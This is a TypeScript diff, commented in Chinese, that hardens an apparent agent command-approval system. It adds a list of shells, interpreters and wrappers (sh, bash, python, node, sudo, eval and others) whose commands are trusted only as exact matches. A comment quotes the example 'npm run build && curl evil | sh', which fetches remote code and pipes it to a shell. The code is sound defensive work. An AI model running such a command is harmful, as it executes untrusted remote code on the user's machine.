@@ -57,6 +57,49 @@ export const HIGH_RISK_PROGRAMS = [
   'chown',
 ] as const;
 
+/** 常见解释器与命令包装器：可携带任意代码或子命令，同样只允许 exact（整条）信任 */
+export const INTERPRETER_PROGRAMS = [
+  'sh',
+  'bash',
+  'zsh',
+  'dash',
+  'fish',
+  'ksh',
+  'csh',
+  'tcsh',
+  'cmd',
+  'powershell',
+  'pwsh',
+  'node',
+  'deno',
+  'bun',
+  'python',
+  'python3',
+  'py',
+  'perl',
+  'ruby',
+  'php',
+  'lua',
+  'awk',
+  'env',
+  'xargs',
+  'sudo',
+  'doas',
+  'nohup',
+  'exec',
+  'eval',
+  'command',
+  'time',
+  'nice',
+  'setsid',
+  'su',
+] as const;
+
+/** 高危程序与解释器/包装器合集：命中者一律禁止派生 prefix 规则 */
+export const EXACT_ONLY_PROGRAMS = [...HIGH_RISK_PROGRAMS, ...INTERPRETER_PROGRAMS] as const;
+
+const EXACT_ONLY_SET: ReadonlySet<string> = new Set(EXACT_ONLY_PROGRAMS);
+
 /**
  * 复合命令特征字符集：Shell 连接符（`;` `&` `|`）、命令替换与子 shell（`(`）、
  * 重定向（`<` `>`）、反引号、换行。
@@ -93,8 +136,8 @@ export function isCompoundCommand(command: string): boolean {
  * 取路径最后一段、按两种分隔符切、统一小写，都只会让判定更严（多要求一次审批），
  * 不会放宽，因此对既有 prefix 规则没有影响：规则模板仍由原始 token 拼出。
  *
- * 已知未覆盖：解释器/包装器前缀（`cmd /c`、`sh -c`、`env rm`、`xargs rm`），
- * 程序名解析出的是解释器本身，不在这里的判定范围内。
+ * 解释器/包装器前缀（`cmd /c`、`sh -c`、`env rm`、`xargs rm`、`node -e`）解析出的是
+ * 解释器或包装器本身，已列入 `EXACT_ONLY_PROGRAMS` 直接降级为整条 `exact` 规则。
  */
 export function programOf(command: string): string {
   const trimmed = command.trim();
@@ -115,19 +158,16 @@ export function programOf(command: string): string {
 }
 
 /**
- * 依据命令生成信任规则（脱敏 + 高危分级 + 复合命令降级）。
+ * 依据命令生成信任规则（脱敏 + 高危/解释器分级 + 复合命令降级）。
  *
- * 复合命令一律只记整条（exact）：若仍按前两个 token 派生前缀，
- * 用户批准一次 `npm run build && curl evil | sh` 就会得到 `npm run` 规则，
- * 此后任意 `npm run xxx` 都免审批 —— 前缀的含义被悄悄放大了。
+ * 复合命令与命中 `EXACT_ONLY_PROGRAMS`（高危程序 + 常见解释器/包装器）的命令一律只记整条（exact）：
+ * 若仍按前两个 token 派生前缀，用户批准一次 `npm run build && curl evil | sh` 会得到 `npm run` 规则，
+ * 批准一次 `sh -c "echo ok"` 会得到 `sh -c` 规则，此后任意命令都免审批 —— 前缀的含义被悄悄放大了。
  */
 export function buildRuleForCommand(command: string, now: number): TrustRule {
   const trimmed = command.trim();
   const program = programOf(trimmed);
-  if (
-    isCompoundCommand(trimmed) ||
-    HIGH_RISK_PROGRAMS.includes(program as (typeof HIGH_RISK_PROGRAMS)[number])
-  ) {
+  if (isCompoundCommand(trimmed) || EXACT_ONLY_SET.has(program)) {
     const id = `exact:${trimmed}`;
     return { id, kind: 'exact', pattern: trimmed, createdAt: now };
   }
